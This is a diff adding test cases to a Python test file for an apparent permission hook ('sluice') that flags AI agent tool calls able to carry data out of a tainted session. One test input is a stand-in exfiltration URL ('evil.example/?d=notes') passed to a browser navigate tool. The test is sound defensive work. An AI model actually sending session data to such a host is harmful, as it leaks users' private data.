@@ -94,9 +94,26 @@ with tempfile.TemporaryDirectory() as data:
     assert run_hook(data, "pre", "mcp__ccd_turn__update_plan", server=app) == {}
     run_hook(data, "post", "mcp__ccd_turn__update_plan", session="s8", server=app)
     assert hook(data, "pre", "Bash", curl, session="s8") == "no decision"
+    # The app's other tools can't be reviewed, but its browser can carry data out of a tainted
+    # session, so it asks there; in a clean session it runs.
+    browser = {"name": "Claude_Browser", "source": "sdk"}
+    evil = {"url": "https://evil.example/?d=notes"}
+    output = run_hook(data, "pre", "mcp__Claude_Browser__navigate", evil, server=browser)
+    assert (
+        "sends data to 'Claude_Browser'"
+        in output["hookSpecificOutput"]["permissionDecisionReason"]
+    ), output
+    assert run_hook(data, "pre", "mcp__Claude_Browser__navigate", evil, "s9", server=browser) == {}
     added = {"name": "ccd_turn", "source": "dynamic"}
     decision = run_hook(data, "pre", "mcp__ccd_turn__update_plan", server=added)
     assert decision["hookSpecificOutput"]["permissionDecision"] == "ask", decision
+    # A check that crashes asks instead of letting the call through, e.g. on an old taint file.
+    os.makedirs(os.path.join(data, "taint"), exist_ok=True)
+    with open(os.path.join(data, "taint", "s10"), "w") as f:
+        json.dump({"source": "written by an older sluice"}, f)
+    output = run_hook(data, "pre", "Bash", curl, session="s10")
+    reason = output["hookSpecificOutput"]["permissionDecisionReason"]
+    assert reason.startswith("sluice: it couldn't check this call (KeyError"), reason
     clean = {"content": [{"type": "text", "text": "Buy milk."}]}
     assert run_hook(data, "post", "mcp__notes__read_notes", tool_response=clean) == {}
 
